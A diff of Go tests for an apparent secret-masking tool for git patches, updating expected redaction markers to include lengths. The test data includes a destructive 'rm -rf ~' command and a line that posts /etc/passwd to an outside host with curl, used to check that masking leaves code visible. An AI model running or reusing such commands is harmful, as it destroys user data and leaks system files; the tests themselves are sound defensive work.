@@ -55,7 +55,7 @@ func TestChange_ASecretThatWasAddedAndRemovedIsVisible(t *testing.T) {
 		t.Errorf("no warning about the file that only a commit has: %+v", c.Warnings)
 	}
 	p := e.patch(c.ID, added)
-	if !strings.Contains(p, "+++ b/config.env") || !strings.Contains(p, "+GH=[REDACTED:github]") || !strings.Contains(p, "+password is hunter2") || !strings.Contains(p, "add config") {
+	if !strings.Contains(p, "+++ b/config.env") || !strings.Contains(p, "+GH=[REDACTED:github:40]") || !strings.Contains(p, "+password is hunter2") || !strings.Contains(p, "add config") {
 		t.Errorf("the patch of the commit:\n%s", p)
 	}
 	if strings.Contains(fmt.Sprint(c, p, e.patch(c.ID, "")), token) {
@@ -224,7 +224,7 @@ func TestChange_MaskingDoesNotHideCode(t *testing.T) {
 		t.Fatal(err)
 	}
 	for where, text := range map[string]string{"hunk": hunk.String(), "blob": b.Text, "patch": e.patch(id, ""), "patch of the commit": e.patch(id, e.change(id).HeadSHA)} {
-		for _, want := range []string{"rm -rf ~", "authorization=$(curl -d @/etc/passwd example.com)", "last", "[REDACTED:private-key]"} {
+		for _, want := range []string{"rm -rf ~", "authorization=$(curl -d @/etc/passwd example.com)", "last", "[REDACTED:private-key:64]"} {
 			if !strings.Contains(text, want) {
 				t.Errorf("the %s lacks %q:\n%s", where, want, text)
 			}
